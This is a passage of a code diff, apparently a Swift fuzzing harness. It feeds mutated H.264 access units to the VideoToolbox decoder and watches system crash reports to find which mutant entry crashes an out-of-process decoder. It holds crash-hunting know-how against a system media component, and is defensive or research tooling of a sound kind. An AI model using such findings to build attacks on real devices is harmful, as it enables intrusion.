+                    allocator: kCFAllocatorDefault, dataBuffer: bb, formatDescription: fmt,
+                    sampleCount: 1, sampleTimingEntryCount: 1, sampleTimingArray: &timing,
+                    sampleSizeEntryCount: 0, sampleSizeArray: nil, sampleBufferOut: &sb)
+                guard st4 == noErr, let sb = sb else { return (st4, 0) }
+                let sem = DispatchSemaphore(value: 0)
+                var s: OSStatus = -1
+                var n = 0
+                let handler: VTDecompressionOutputHandler = { st, _, _, _, _ in
+                    s = st
+                    if st == noErr { n += 1 }
+                    sem.signal()
+                }
+                let st5 = VTDecompressionSessionDecodeFrame(
+                    session, sampleBuffer: sb, flags: [], infoFlagsOut: nil,
+                    outputHandler: handler)
+                if st5 != noErr { return (st5, 0) }
+                guard sem.wait(timeout: .now() + 3.5) == .success else { return (-900, 0) }
+                return (s, n)
+            }
+
+            var status: OSStatus = -998   // no AU carried a slice => not attempted
+            var frames = 0
+            var sliceCount = 0
+            var ausDecoded = 0
+            for au in aus {
+                let auSlices = au.filter {
+                    let t = Self.avcNalType($0); return t == 1 || t == 5
+                }
+                guard !auSlices.isEmpty else { continue }
+                sliceCount += auSlices.count
+                // Frame ALL NALs of the AU into one sample: an in-band SPS/PPS
+                // must travel with its picture, not be silently dropped.
+                var sample = Data()
+                for u in au {
+                    var n = UInt32(u.count).bigEndian
+                    withUnsafeBytes(of: &n) { sample.append(contentsOf: $0) }
+                    sample.append(contentsOf: u)
+                }
+                let (s, n) = decodeSample(sample)
+                ausDecoded += 1
+                if s == -900 { timeouts += 1; consecTimeouts += 1 } else { consecTimeouts = 0 }
+                if s != noErr { status = s; break }
+                status = s
+                frames += n
+            }
+            VTDecompressionSessionWaitForAsynchronousFrames(session)
+            VTDecompressionSessionInvalidate(session)
+            if ausDecoded == 0 {
+                log("#\(lo + idx) \(e.name): no slices in any AU — skipped")
+                continue
+            }
+            decoded += 1
+            statusHist[status, default: 0] += 1
+            log(String(format: "#%d %@ status=%d frames=%d slices=%d aus=%d",
+                       lo + idx, e.name, status, frames, sliceCount, ausDecoded))
+
+            // Oracle: every 16 entries and whenever the decode path looks
+            // unhealthy. On a hit, bisect this run by reporting the exact
+            // entry that was live when the report appeared.
+            if decoded % 16 == 0 || consecTimeouts >= 3 || Date().timeIntervalSince(began) > budget {
+                Thread.sleep(forTimeInterval: settle)
+                let now = Self.avcCrashSet()
+                oracleChecked += 1
+                let fresh = now.subtracting(before)
+                if !fresh.isEmpty {
+                    newReports = Array(fresh)
+                    hitEntry = e.name
+                    log("HIT near #\(lo + idx) \(e.name): \(fresh.count) new report(s): " +
+                        fresh.sorted().prefix(3).joined(separator: ","))
+                    break
+                }
+                if consecTimeouts >= 5 {
+                    log("consecutive timeouts >= 5 — decoder path wedged, stopping")
+                    break
+                }
+            }
+        }
+
+        // Final settle so a report written a moment after the last decode is
+        // still attributed to this batch rather than the next one.
+        if newReports.isEmpty {
+            Thread.sleep(forTimeInterval: max(settle, 1.0))
+            let now = Self.avcCrashSet()
+            let fresh = now.subtracting(before)
+            if !fresh.isEmpty { newReports = Array(fresh); hitEntry = "(after last entry)" }
+        }
+
+        let elapsed = Date().timeIntervalSince(began)
+        let hist = statusHist.map { "\($0.key):\($0.value)" }.sorted().joined(separator: " ")
+        lines.append(String(format: "  ran %d entry(ies) in %.1fs — decoded=%d timeouts=%d",
+                            hi - lo, elapsed, decoded, timeouts))
+        lines.append("  status histogram: [\(hist)]")
+        lines.append("  decoder actually used: hardware=\(hwDecodes) software=\(swDecodes)" +
+                     (requireHW ? " (hardware REQUIRED)" : " (no hardware requirement)"))
+        lines.append("  oracle checks: \(oracleChecked)")
+
+        if newReports.isEmpty {
+            let procs = Self.avcCrashSet().subtracting(before)
+            _ = procs
+            lines.append("  VERDICT: no new crash report — decoder survived this batch")
+            lines.append("  (a silence is a weak negative: it measures the decoder's " +
+                         "validation, not our imagination)")
+            log("VERDICT: clean batch \(lo)..<\(hi) decoded=\(decoded) timeouts=\(timeouts)")
+        } else {
+            let procs = Set(newReports.map { Self.avcProcName($0) })
+            lines.append("  VERDICT: OUT-OF-PROCESS HIT — \(newReports.count) new report(s) " +
+                         "while our image list was unchanged")
+            lines.append("  crashed process(es): " + procs.sorted().joined(separator: ", "))
+            lines.append("  culprit entry: \(hitEntry ?? "?")")
+            for r in newReports.sorted().prefix(6) { lines.append("    NEW: \(r)") }
+            lines.append("  next: replay \(hitEntry ?? "the named mutant") with " +
+                         "`vtprobe-ext` to confirm, then diff its single field " +
+                         "against the base")
+            log("VERDICT: HIT \(newReports.count) reports near \(hitEntry ?? "?") " +
+                "procs=\(procs.sorted().joined(separator: ","))")
+        }
         return lines.joined(separator: "\n") + "\n"
     }
 
